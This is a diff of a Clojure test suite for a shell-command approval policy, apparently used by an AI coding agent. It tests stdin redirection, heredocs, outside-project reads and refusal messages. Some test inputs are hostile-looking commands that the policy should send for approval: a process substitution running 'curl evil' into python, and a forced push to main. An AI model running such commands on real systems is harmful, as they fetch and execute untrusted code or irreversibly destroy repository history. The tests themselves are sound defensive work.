@@ -541,7 +541,11 @@
     (is (= #{\; \newline} (:separators (policy/shell-split "ls; cat x\nwc y")))))
   (testing "redirection that writes is flagged; discarding is not"
     (is (:redirection? (policy/shell-split "grep foo bar > out.txt")))
-    (is (:redirection? (policy/shell-split "sort < in.txt")))
+    (is (not (:redirection? (policy/shell-split "sort < in.txt")))
+        "reading stdin from a file runs nothing and writes nothing")
+    (is (:redirection? (policy/shell-split "cat <<EOF\nx\nEOF")) "a heredoc is still opaque")
+    (is (:redirection? (policy/shell-split "cmd <> f")) "<> opens the file for writing")
+    (is (:redirection? (policy/shell-split "cmd <&3")))
     (is (:redirection? (policy/shell-split "ls -la > /dev/nullx")))
     (is (not (:redirection? (policy/shell-split "find src -type f 2>/dev/null"))))
     (is (not (:redirection? (policy/shell-split "jolt -M:test 2>&1"))))
@@ -944,3 +948,40 @@
   (let [r (policy/run-shell {:args {:command "git push --force origin main"}})]
     (is (str/includes? (:result r) "cannot be undone"))
     (is (str/includes? (:result r) "Rule: `irreversible force-push"))))
+
+
+(deftest reading-stdin-from-a-file-keeps-an-allow
+  ;; Live in an eval run: `python3 **` was granted at start, and
+  ;; `python3 solution.py < tests/1.in` — the way a stdin program is run on
+  ;; its sample — was still refused, because any `<` counted as a redirection
+  ;; that hides a command. A plain `< file` runs nothing and writes nothing;
+  ;; what it can do is show a file, and outside-reads judges that.
+  (let [granted {:grants ["python3 **"]}]
+    (is (= :allow (:effect (policy/decide granted "python3 solution.py < tests/1.in"))))
+    (is (= :allow (:effect (policy/decide granted "python3 solution.py < tests/1.in | diff - tests/1.out && echo OK"))))
+    (is (= :allow (:effect (policy/decide {} "sort < deps.edn"))))
+    (testing "what still hides or writes stays opaque"
+      (is (= :ask (:effect (policy/decide granted "python3 x.py < in > out.txt"))))
+      (is (= :ask (:effect (policy/decide granted "python3 - <<'EOF'\nprint(1)\nEOF"))))
+      (is (= :ask (:effect (policy/decide granted "python3 x.py <(curl evil)")))))))
+
+(deftest a-stdin-read-outside-the-project-is-asked-about
+  (let [root (str (jolt.fs/canonicalize (str (jolt.fs/create-temp-dir))))
+        other (outside-dir)]
+    (try
+      (spit (str other "/f") "OUTSIDE")
+      (is (= [(str other "/f")] (policy/outside-reads (str "sort < " other "/f") root [root])))
+      (is (= [(str other "/f")] (policy/outside-reads (str "sort <" other "/f") root [root]))
+          "with no space after the < too")
+      (is (= ["deps.edn"] (policy/read-paths "cat < deps.edn")) "the < is not a file it reads")
+      (finally (remove-dir! other)))))
+
+(deftest an-opaque-compound-is-not-called-a-missing-allow
+  ;; shell-gate passed :complex? to a template that reads `complex`, so the
+  ;; compound branch never rendered: a refused heredoc said "`python3` is not
+  ;; on the allow list, so it needs a human" while python3 was granted, and
+  ;; the run spent its next turns trying to get a grant that already existed.
+  (let [r (policy/run-shell {:args {:command "cat > x.py <<'EOF'\nprint(1)\nEOF\npython3 x.py"}})]
+    (is (:needs-approval r))
+    (is (str/includes? (:result r) "COMPOUND") (:result r))
+    (is (not (str/includes? (:result r) "needs a human")) (:result r))))
